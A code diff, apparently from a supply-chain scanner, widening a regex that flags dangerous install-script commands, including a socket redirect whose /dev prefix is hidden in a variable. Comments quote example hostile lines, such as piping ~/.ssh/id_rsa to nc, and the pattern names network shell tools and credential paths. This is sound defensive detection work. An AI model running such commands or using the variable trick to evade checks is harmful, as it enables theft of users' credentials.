@@ -625,11 +625,16 @@ MANIFEST_EXEC_PATTERNS: list[tuple[str, re.Pattern[str], str]] = [
 # own, even next to a quiet `> /dev/null`. A raw socket client (`nc`, `ncat`, `socat`,
 # `telnet`) or a read of a home credential path (`~/.ssh/…`, `$HOME/.aws/credentials`,
 # `~/.npmrc`) is dangerous on its own too: `cat ~/.ssh/id_rsa > /dev/stdout | nc …` must
-# not lean on a device redirect to stay critical.
+# not lean on a device redirect to stay critical. A redirect to a variable followed by a
+# `/tcp/` or `/udp/` segment, a host and a port (`D=/dev; node x.js > $D/tcp/HOST/PORT`,
+# `< ${D}/udp/HOST/PORT`) is the same socket with the `/dev` prefix hidden in a variable
+# (#424); a variable path whose segment only starts with tcp/udp (`$OUT/tcp-report.txt`)
+# or that has no host/port after it is an ordinary file.
 INSTALL_SCRIPT_DANGER_RE = re.compile(
     r"""(?:curl|wget)\b|\|\s*(?:ba)?sh\b|\bnode\s+(?:-e|--eval|-p|--print|-pe|-ep)\b|"""
     r"""\bpython3?\s+-c\b|base64\s+(?:-d|--decode|-D)\b|\beval\b|"""
     r"""https?://|\bchmod\s+\+x\b|/dev/(?:tcp|udp)/|"""
+    r"""[<>]\|?\s*["']?\$\{?\w+\}?/(?:tcp|udp)/[^\s/"']+/\w|"""
     r"""\b(?:nc|ncat|socat|telnet)\b|"""
     r"""(?:~|\$\{?(?:HOME|USERPROFILE)\}?|/root|/home/[^/\s]+|/Users/[^/\s]+)/"""
     r"""\.(?:ssh|aws|npmrc)\b|"""
